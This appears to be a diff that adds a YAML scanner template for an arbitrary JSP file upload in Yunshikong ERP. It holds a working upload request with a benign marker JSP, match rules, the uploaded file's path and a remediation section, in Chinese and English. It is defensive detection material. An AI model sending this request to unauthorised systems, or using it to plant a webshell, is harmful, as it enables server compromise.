@@ -1,0 +1,134 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0090
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /servlet/fileupload/gpy
+    Headers: 'Content-Type: multipart/form-data; boundary=4eea98d02AEa93f60ea08dE3C18A1388'
+    PostData: |-
+      --4eea98d02AEa93f60ea08dE3C18A1388
+      Content-Disposition: form-data; name="file"; filename="random_str.jsp"
+      Content-Type: application/octet-stream
+
+      <% out.println("random_str"); %>
+      --4eea98d02AEa93f60ea08dE3C18A1388--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: random_str.jsp
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 云时空社会化商业ERP任意文件上传
+    Description: |-
+      ```
+      POST /servlet/fileupload/gpy HTTP/1.1
+      Host: ip:8090
+      Cache-Control: max-age=0
+      Upgrade-Insecure-Requests: 1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/118.0.5993.90 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      Accept-Encoding: gzip, deflate, br
+      Accept-Language: zh-CN,zh;q=0.9
+      Connection: close
+      Content-Type: multipart/form-data; boundary=4eea98d02AEa93f60ea08dE3C18A1388
+      Content-Length: 220
+
+      --4eea98d02AEa93f60ea08dE3C18A1388
+      Content-Disposition: form-data; name="file"; filename="random_str.jsp"
+      Content-Type: application/octet-stream
+
+      <% out.println("random_str"); %>
+      --4eea98d02AEa93f60ea08dE3C18A1388--
+      ```
+      ![0a88234fdcf3709606fc26191caf848e](https://github.com/wy876/POC/assets/139549762/a7eb2358-6f1c-4d09-b76a-03a96a453da6)
+
+      访问上传文件
+      /uploads/pics/2023-12-9/random_str.jsp
+      上传请求里带的文件名是 `random_str.jsp`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。
+      本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 指纹：app="云时空社会化商业ERP系统"
+  en:
+    Name: Yunshikong Socialized Business ERP Arbitrary File Upload
+    Description: |-
+      ```
+      POST /servlet/fileupload/gpy HTTP/1.1
+      Host: ip:8090
+      Cache-Control: max-age=0
+      Upgrade-Insecure-Requests: 1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/118.0.5993.90 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      Accept-Encoding: gzip, deflate, br
+      Accept-Language: zh-CN,zh;q=0.9
+      Connection: close
+      Content-Type: multipart/form-data; boundary=4eea98d02AEa93f60ea08dE3C18A1388
+      Content-Length: 220
+
+      --4eea98d02AEa93f60ea08dE3C18A1388
+      Content-Disposition: form-data; name="file"; filename="random_str.jsp"
+      Content-Type: application/octet-stream
+
+      <% out.println("random_str"); %>
+      --4eea98d02AEa93f60ea08dE3C18A1388--
+      ```
+      ![0a88234fdcf3709606fc26191caf848e](https://github.com/wy876/POC/assets/139549762/a7eb2358-6f1c-4d09-b76a-03a96a453da6)
+
+      Access the uploaded file
+      /uploads/pics/2023-12-9/random_str.jsp
+      The filename carried in the upload request is `random_str.jsp`, **and** the response returns a success status with the filename echoed in the response body → the server is judged to have accepted the upload (most upload endpoints return a file path/URL containing the filename on success).
+      This template only proves that the file was accepted, **which does not mean it is executable** — proving getshell requires visiting the uploaded path afterwards (a second step), but the corpus does not provide that path, so it was not generated; if the target echoes the request body as-is (form echo page), a false positive may occur, please verify manually.
+    Solution: The upload endpoint must require authentication and enforce dual validation of whitelisted extensions + Content-Type; rename uploaded files (do not keep user-supplied filenames) and store them outside the web root; disable script parsing in upload directories (e.g., Nginx `location ^~ /uploads { }` that does not forward to PHP).
+    AffectedProducts: 'Fingerprint: app="云时空社会化商业ERP系统"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
